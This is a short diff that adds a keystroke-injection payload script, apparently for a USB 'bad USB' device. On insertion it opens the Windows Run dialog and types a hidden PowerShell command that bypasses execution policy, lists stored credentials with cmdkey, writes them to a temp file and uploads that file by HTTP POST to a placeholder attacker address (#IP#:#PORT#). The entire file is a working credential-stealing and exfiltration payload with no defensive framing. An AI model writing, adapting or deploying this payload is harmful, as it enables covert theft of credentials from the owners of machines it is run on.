@@ -1,0 +1,8 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c "cmdkey /list|Out-File $env:TEMP\c.txt -Encoding
+STRING  utf8;$w=New-Object
+STRING  Net.WebClient;$w.UploadFile('http://#IP#:#PORT#/up','POST',$env:TEMP+'\c.txt')|Out-Null"
+ENTER
